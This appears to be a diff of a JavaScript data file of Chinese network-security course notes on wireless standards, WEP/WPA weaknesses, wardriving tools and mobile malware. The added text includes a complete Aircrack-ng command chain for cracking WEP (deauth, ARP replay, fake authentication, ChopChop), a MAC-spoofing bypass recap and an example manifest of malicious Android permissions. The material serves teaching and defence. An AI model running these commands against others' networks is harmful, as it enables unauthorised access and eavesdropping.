-        '无线网络分为 IEEE 阵营与 ITU 蜂窝移动阵营。IEEE 802 三大无线标准须精准区分：**802.11**（WLAN / WiFi，典型覆盖约 100 米）、**802.15**（WPAN 无线个域网，短距低功耗，含 802.15.1 蓝牙、802.15.3 UWB、802.15.4 ZigBee）及 **802.16**（WMAN / WiMax 无线城域网）。此外，卫星通信涵盖海事/应急卫星电话（铱星、我国天通一号）、全球定位导航（北斗、GPS、GLONASS、伽利略）、星际宽带互联网及业余无线电卫星（UV 频段，我国需持 A 证及以上发射）。',
+        '1. IEEE 802 无线家族、ITU 蜂窝与卫星通信网',
+        '无线网络分两大阵营：**IEEE 阵营**含 **802.11（WLAN/WiFi，~100m）**、**802.15（WPAN 个域网，~10m：802.15.1 蓝牙 / 802.15.3 UWB 55Mbps / 802.15.4 ZigBee）**、**802.16（WMAN/WiMax）**；**ITU 阵营**含 2G/2.5G（GSM/GPRS）→ 3G（WCDMA/CDMA2000/TD-SCDMA）→ 4G（LTE）。卫星通信覆盖卫星电话（铱星、天通一号）、卫星广播电视、定位（北斗/GPS/GLONASS/伽利略）、星际互联网及业余无线电卫星（UV 频段，我国持 A 证及以上方可发射，含天宫空间站）。',
       ],
       [
-        '2. 802.11 核心工作机制与联网四阶段',
-        '802.11 规范物理层与 MAC 层。因无线收发器难以在发射同时检测信道碰撞，其 MAC 层采用**带冲突避免的载波侦听多路访问（CSMA/CA）**。拓扑模式分 **Infrastructure（基础架构模式，由 AP 集中接入）** 与 **Ad hoc（无中心自组网）**；两大标识符为 **SSID（WiFi 网络名）** 与 **BSSID（AP 设备的物理 MAC 地址）**。无线终端接入 WiFi 须依次走完四个步骤：① **信道扫描**发现可用 AP → ② **认证过程**（按开放/WEP/WPA/WPA2 协议核验口令）→ ③ **关联过程**（建立二层链路关联）→ ④ **DHCP**（获取 IP 配置连通上层网络）。',
+        '2. 802.11 基础架构与终端联网四步流程',
+        '802.11 规范物理层与 MAC 层，因无线无法边发边听碰撞而采用 **CSMA/CA（冲突避免）**；工作模式分 **Infrastructure**（经 AP 转发）与 **Ad hoc**（无中心点对点）；标识 **SSID**（WiFi 网络名）与 **BSSID**（AP 的 MAC 地址）。终端入网四步：**信道扫描 → 认证（Authentication）→ 关联（Association）→ DHCP（获取 IP）**。',
       ],
     ],
     example:
-      '【概念易错】同一校园内多个教学楼的 AP 可以广播相同的 **SSID**（如 `uestc-wifi`）以方便漫游，但每一台 AP 无线网卡对应的 **BSSID**（MAC 地址）都是唯一的。',
+      '【概念易错】同一高校内所有教学楼 AP 可广播同一 **SSID**（如 `uestc-wifi`）方便漫游，但每台 AP 无线网卡对应的 **BSSID**（物理 MAC）均唯一！',
   },
   kp47: {
     sections: [
       [
-        '1. 802.11 四大安全弱点与威胁机理',
-        '无线局域网通过开放空间电波广播数据，导致三大天然弱点——**无明确物理边界、共享传输介质、难以对窃听/伪造源物理溯源**，进而衍生出四大核心安全威胁：① **窃听**——在不加密或弱加密 WiFi 覆盖范围内（哪怕隔墙室外），攻击者用监听网卡即可静默截获全部空口数据帧；② **注入**——开放共享介质允许攻击者随意伪造管理帧或数据帧注入信道；③ **信道抢占/干扰**——发射同频强干扰电波或海量伪造帧实施物理/MAC 层 DoS，且隐蔽难追踪；④ **身份假冒**——破解口令或伪造合法终端 MAC 地址非法接入内网。',
+        '1. 802.11 四大安全弱点与威胁',
+        '开放空间电波传播带来三大弱点——**无明确物理边界、共享传输介质、难以物理溯源**，直接衍生四大安全威胁：① **窃听**（未加密/弱加密静默抓包）；② **注入**（随意伪造帧注入共享信道）；③ **信道抢占/干扰**（电波抢占或电磁干扰造成 DoS）；④ **身份假冒**（破解口令或伪造合法 MAC 非法接入）。',
       ],
       [
-        '2. 无线踩点（WarWalking / WarCycling / WarDriving）装备与软件',
-        '发起无线攻击前的侦察称为**无线踩点**，按载体分为步行（WarWalking）、骑行（WarCycling）和驾车（WarDriving）。硬件装备包含高增益定向/全向天线、支持监听与**帧注入**的无线网卡芯片（**强烈建议 Linux 平台**，Windows 驱动通常不支持帧注入）以及北斗/GPS 定位模块。代表侦察软件中，Linux 下的 **Kismet** 综合性能最佳（支持被动发现隐藏 SSID），Windows 下的 **NetStumbler** 虽支持 GPS 但对禁止广播 SSID 的 AP 无效；采集坐标后可导入 Google Earth 或 StumbVerter 绘制热点地理分布图。',
+        '2. 无线踩点装备与软件（WarWalking / WarCycling / WarDriving）',
+        '侦察硬件：高增益定向/全向天线（10/16/24 dBm，SMA/RP-SMA/MMCX 接口）、支持监听与**帧注入**的无线网卡（**强烈推荐 Linux/Kali**，Windows 网卡通常不支持帧注入）、北斗/GPS 定位模块。软件：Linux 首选 **Kismet**（被动探测强，可发现隐藏 SSID）；Windows 用 **NetStumbler**（对禁广播 SSID 无效，生成 `.ns1` 转 `.kml` 导入 Google Earth）、Cellular-Z 与 JiGLE。',
       ],
     ],
     example:
-      '【工具比较】若目标办公楼 AP 关闭了 SSID 广播（隐藏网络），使用 Windows 的 NetStumbler 将扫描不到该 AP，而使用 Linux 下的被动监听工具 **Kismet** 仍可捕获其通信并探测出 SSID。',
+      '【工具比较】若目标 AP 关闭了 SSID 广播（隐藏网络），Windows 下的 NetStumbler 无法发现它，而 Linux 下的被动监听工具 **Kismet** 仍可捕获其通信并探测出真实 SSID。',
   },
   kp48: {
     sections: [
       [
-        '1. 四代 WiFi 加密协议安全性横向对比',
-        'WiFi 接入安全经历了从裸奔到强加密的四级跃迁：① **完全开放式网络**：零加密，覆盖区内任何匿名设备均可关联蹭网并被 Wireshark/airodump 直接嗅探 HTTP/POP3 等明文流量；② **WEP**：采用 RC4 流密码 + 24 位明文 IV + CRC32 校验，存在严重设计缺陷，数分钟即可破解；③ **WPA**：为兼容旧硬件推出的临时过渡标准，采用 **TKIP（仍基于 RC4 但引入动态重密钥 Rekeying）**，显著优于 WEP，但个人版（WPA-PSK）若口令较弱仍面临四次握手包离线字典/彩虹表爆破；④ **WPA2**：完整落地 **IEEE 802.11i 标准，升级为高强度 AES / CCMP 加密算法**，企业版更结合 **802.1X + RADIUS** 认证服务器杜绝共享口令泄露风险，但个人版（WPA2-PSK）同样须设置高复杂度强口令抵御离线爆破。',
+        '1. 开放/WEP/WPA/WPA2/WPA3 安全演进与 TKIP 历史缺陷',
+        'WiFi 加密从弱到强演进：① **开放网络**（全明文）；② **WEP**（RC4 + 24 位明文 IV + CRC32，极易秒破）；③ **WPA**（TKIP = RC4 + 动态重密钥，2008 Tews-Beck 攻破短包解密、2009 Halvorsen 18 分钟可注入 596B 恶意包）；④ **WPA2**（802.11i **AES/CCMP**，企业版配 **802.1X + RADIUS**；个人版怕弱口令爆破且旧端受 KRACK 影响）；⑤ **WPA3**（SAE 蜻蜓握手 + 前向保密）。',
       ],
       [
-        '2. 破除误区：MAC 过滤与隐藏 SSID 的脆弱性',
-        '许多管理员误以为开启“MAC 地址白名单过滤”与“禁止广播 SSID”即可高枕无忧，实则二者均属弱防护：① **MAC 地址过滤**：802.11 帧头中的源/目的 MAC 地址全程**明文传输**（即使开启加密也不加密帧头），攻击者只需抓包记录一台在线合法终端的 MAC 并修改自己网卡 MAC 即可瞬间绕过；② **禁止 SSID 广播**：仅使 AP 在 Beacon 信标帧中隐藏名称，每当合法终端搜索或重连该网络时，其 Probe/关联帧依然会暴露真实 SSID（攻击者甚至可发 Deauth 强制合法终端重连以被动捕获 SSID）。',
+        '2. 破除误区：MAC 过滤与隐藏 SSID 为何不够安全',
+        '**MAC 地址过滤**：802.11 帧头 MAC 全程明文传输（即使加密也不加密帧头），抓包拿到在线合法终端 MAC 后直接修改本机网卡 MAC 即可绕过。**禁止 SSID 广播**：仅在 Beacon 帧隐藏名称，合法终端重连/Probe 仍会暴露真实 SSID（发 Deauth 踢下线更可立即捕获）。企业防御须结合**物理层缩窄覆盖（定向天线）+ 链路层 802.1X/RADIUS + 网络层二次认证隔离**。',
       ],
     ],
     example:
-      '【安全加固建议】家庭与企业无线网应彻底弃用开放网络与 WEP，优先启用 **WPA2（AES/CCMP）** 及以上标准；个人版配置长随机强密码，企业级部署 **802.1X + RADIUS** 双向身份认证。',
+      '【实验复盘】课件理科 1#楼攻击实验 2：破解 WEP 密钥后仍无法上网，原因有二——① 无 DHCP 应答（需先用 `airdecap-ng` 解密抓包查出网段手工配静态 IP）；② 开启了 MAC 白名单（需把网卡 MAC 伪装成抓包所见的活跃主机 MAC）！',
   },
   kp49: {
     sections: [
       [
-        '1. WEP 协议致命缺陷与统计学破解演进',
-        'WEP 设计初衷仅为“提供近似有线网的防窃听能力”，并非严谨的密码认证体系，存在四大结构性软肋：① 全网长期共享同一把静态密钥；② RC4 流加密算法存在弱密钥相关性；③ **24 位 IV（初始化向量）空间仅 $$2^{24} \\approx 1677\\text{ 万}$$ 且明文传输**，按生日悖论数千包即可能碰撞复用，且缺乏防重放校验，允许攻击者重放 ARP 请求包瞬间激发海量含不同 IV 的加密数据；④ 缺乏强身份认证，允许攻击者建立伪连接（FakeAuth），哪怕网络中毫无合法客户端也能主动激发流量。破解的核心突破口在于 **802.11 帧 SNAP 标头首字节恒定为 `0xAA`**，因此 `密钥流首字节 = 密文首字节 XOR 0xAA`。收集足够多不同 IV 的数据包后经统计学相关排序即可还原 WEP 密钥：2001 年 **FMS 攻击**需约 **600 万 IV**（50% 概率）→ 2004 年 **KoreK 攻击**降至 **70 万 IV** → 2007 年 **PTW 攻击**仅需约 **4 万完整报文**即可实现秒级破解！',
+        '1. WEP 缺陷、SNAP `0xAA` 推导与破解算法演进',
+        'WEP 存在四大结构软肋：① 静态共享密钥不轮换；② RC4 流密码弱；③ **24 位 IV 明文传输**（空间仅 $$2^{24} = 16{,}777{,}216$$ 必重复，允许 ARP 重放激发海量包）；④ 无强认证允许伪连接（FakeAuth）。破解关键在于 **802.11 SNAP 标头首字节恒定为 `0xAA`**，因此 `Keystream[0] = Cipher[0] XOR 0xAA`。统计还原 50% 成功率所需抓包量：**FMS（2001，600 万 IV）→ KoreK（2004，70 万 IV）→ PTW（2007，约 4 万完整报文）**；另有 FMS 改进法约 2.42 万报文。',
       ],
       [
-        '2. Aircrack-ng 完整破解工具链与注入模式',
-        '经典的 **Aircrack-ng** 无线审计套件由五大模块协同作战：① `airmon-ng` 将无线网卡切入监听（Monitor）模式；② `airodump-ng` 扫描目标信道并捕获含 IV 的 `.cap` 数据包；③ `aireplay-ng` 执行主动注入激发流量；④ `aircrack-ng` 对捕获的 IV 报文执行 PTW/FMS/KoreK 统计破解还原密钥；⑤ `airdecap-ng` 利用破出的密钥离线解密捕获流量。牢记 `aireplay-ng` 六种常用攻击模式：**`-0` Deauth**（强制踢掉合法客户端触发重连）、**`-1` FakeAuth**（无客户端时与 AP 建立伪关联）、**`-2` Interactive**（交互选包注入）、**`-3` ARP-request 重放**（最高效的流量放大引擎）、**`-4` ChopChop**（边注入边逐字节解密明文）、**`-5` Fragment**（碎片攻击获取密钥流）。',
+        '2. Aircrack-ng 三种场景完整实战 Bash 命令链',
+        '套件含 7 组件：`airmon-ng`/`airodump-ng`/`aireplay-ng`/`aircrack-ng`/`airdecap-ng`/`packetforge-ng`/`airtun-ng`。\n```bash\n# 前置：启动监听模式，扫描目标 AP 的 BSSID 与信道\nairmon-ng start wlan0 1\nairodump-ng --ivs -w cap1 -c 1 --bssid <AP_BSSID> wlan0mon\n\n# 场景 1：有客户端且流量大 -> 直接监听收满 IV 后离线破解\naircrack-ng -n 64 -b <AP_BSSID> cap1-01.ivs\n\n# 场景 2：有客户端但流量小 -> Deauth(-0) 抓 ARP 请求后重放放大(-3)\naireplay-ng -0 5 -a <AP_BSSID> -c <STA_MAC> wlan0mon\naireplay-ng -3 -b <AP_BSSID> -h <MY_MAC> wlan0mon\n\n# 场景 3：无客户端 -> 伪关联(-1) + ChopChop(-4)/Fragment(-5) 造包再重放\naireplay-ng -1 0 -e "<SSID>" -a <AP_BSSID> -h <MY_MAC> wlan0mon\naireplay-ng -4 -b <AP_BSSID> -h <MY_MAC> wlan0mon\n# 离线用破出的 WEP 密钥解密捕获流量包\nairdecap-ng -w <HEX_KEY> cap1-01.cap\n```',
       ],
     ],
     example:
-      '【实战流程串联】破解无客户端在线的 WEP 热点标准步骤：`airmon-ng` 开启监听 → `airodump-ng` 锁定 BSSID/信道抓包 → `aireplay-ng -1` 伪关联 → `aireplay-ng -3` 实施 ARP 重放快速收集 4 万+ 完整报文 → `aircrack-ng` 借 PTW 算法秒出 WEP 密钥。',
+      '【Windows 平台局限】Windows 下因网卡驱动通常不支持主动帧注入，只能借 OmniPeek / WinAirCrack 被动傻等约 30 万个 WEP 报文（极慢）；Linux（Kali）支持注入数分钟即可凑够 PTW 所需 4 万包！',
   },
   kp50: {
     sections: [
       [
-        '1. 移动终端与 IoT 恶意代码四大标志性案例',
-        '智能手机等移动终端（MT，不含笔记本）受限于电池续航与计算资源，且同时具备蜂窝/WiFi/蓝牙等多重空中接入通道；物联网（IoT）设备则普遍存在默认弱口令与固件缺乏维护机制的通病。课程重点剖析四类代表性威胁：① **O 泡果奶（2020.10.13）**——借高校 QQ/微信群社工扩散的 Android 恶搞恶意程序，强制最大音量播放音频干扰用户；② **xHelper**——潜伏在 Android NDK 原生层的“杀不死”顽固病毒，利用 Linux 内核著名的脏牛漏洞（**Dirty COW, CVE-2016-5195**）提权并将核心模块写入系统只读分区，即使恢复出厂设置或手动卸载也能重新复活；③ **XcodeGhost**——震动 iOS 生态的典型**供应链/水坑攻击**，攻击者在第三方网盘投放被篡改的非官方 Xcode 开发工具，导致数千款正规 App 在编译阶段被自动植入恶意代码并通过官方审核；④ **Mirai**——自动扫描全网开放 Telnet/SSH 且使用默认出厂弱口令的摄像头与路由器，组建成百万级 IoT 僵尸网络发动超大规模 DDoS 攻击。',
+        '1. Android `AndroidManifest.xml` 高危权限剖析与四大平台案例',
+        '审计 Android APK 的第一步是反编译查看 `AndroidManifest.xml` 是否过度索要远超业务范围的敏感权限：\n```xml\n<!-- 恶意 APK 常见过度申请的高危权限组合（AndroidManifest.xml） -->\n<manifest package="com.fake.wallpaper">\n  <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" /> <!-- 开机自启 -->\n  <uses-permission android:name="android.permission.READ_SMS" />               <!-- 窃取验证码 -->\n  <uses-permission android:name="android.permission.SEND_SMS" />               <!-- 恶意扣费/群发 -->\n  <uses-permission android:name="android.permission.READ_CONTACTS" />          <!-- 窃取通讯录社工 -->\n  <uses-permission android:name="android.permission.RECORD_AUDIO" />           <!-- 后台偷听 -->\n  <uses-permission android:name="android.permission.REQUEST_INSTALL_PACKAGES"/> <!-- 静默诱导装新马 -->\n</manifest>\n```\n课程重点案例：**WinMobile**（Skulls/Cardtrap/Commwarrior）；**Android**（O 泡果奶 2020.10.13 群扩散；**xHelper** 潜伏 NDK 层借 **Dirty COW CVE-2016-5195** 提权改系统分区实现卸载复活）；**iOS**（**XcodeGhost** 污染非官方 Xcode 编译器，AppStore Top 5000 中 76 款感染、影响超 1 亿人，C&C 存在 MITM 漏洞）；**IoT**（2020 捕获 18 万+ 样本，**Mirai** 扫描默认弱口令组网发动史诗级 DDoS）。',
       ],
       [
-        '2. 移动终端恶意代码“收集-分析-检测”闭环体系',
-        '面对移动终端算力有限与变种激增的矛盾，课件给出了完整的分层防护研究框架：① **现场收集层**：协同部署低交互与高交互**移动蜜罐**（模拟蓝牙/网络接口诱捕野外新样本）并汇聚至样本库；② **分析中心层**：开展**动静结合分析**、自动化**特征码提取**以及基于**模型检验的行为特征识别**，生成轻量特征库与抽象行为规则；③ **移动终端检测层**：终端杀软采用面向低功耗环境的高效多模式匹配算法实施特征码扫描，并结合 **API Hooking 技术**实时监控敏感系统调用，拦截越权窃密与自启保活行为。',
+        '2. 移动终端“收集-分析-检测”蜜罐与 API Hooking 闭环框架',
+        '课件（9-1 p14–18）展示的教育部项目三层框架：① **现场收集层**：高低交互式移动蜜罐（模拟智能手机/蓝牙接口与样本服务器）；② **分析中心层**：动静结合分析、特征码自动提取、基于模型检验的行为特征识别，维护样本库/特征码库/抽象行为特征库；③ **移动终端检测层**：轻量化高效多模式特征码匹配 + **API Hooking** 劫持监控敏感系统调用（如拦截短信/通讯录外发与自启）。',
       ],
     ],
     example:
-      '【安全启示】XcodeGhost 证明“即使是封闭审查严格的 iOS 生态，一旦开发工具链（供应链）被污染，同样会大规模失守”；Mirai 则警示“物联网设备出厂强制修改默认口令与关闭非必要远程端口是守住全网防线的底线”。',
+      '【安全启示】XcodeGhost 证明“即使审查极严的封闭 iOS 生态，一旦开发工具链（供应链）被投毒同样大规模沦陷”；Mirai 警示“IoT 设备出厂强制改默认密码与禁非必要 Telnet/SSH 端口是底线”。',
   },
 };
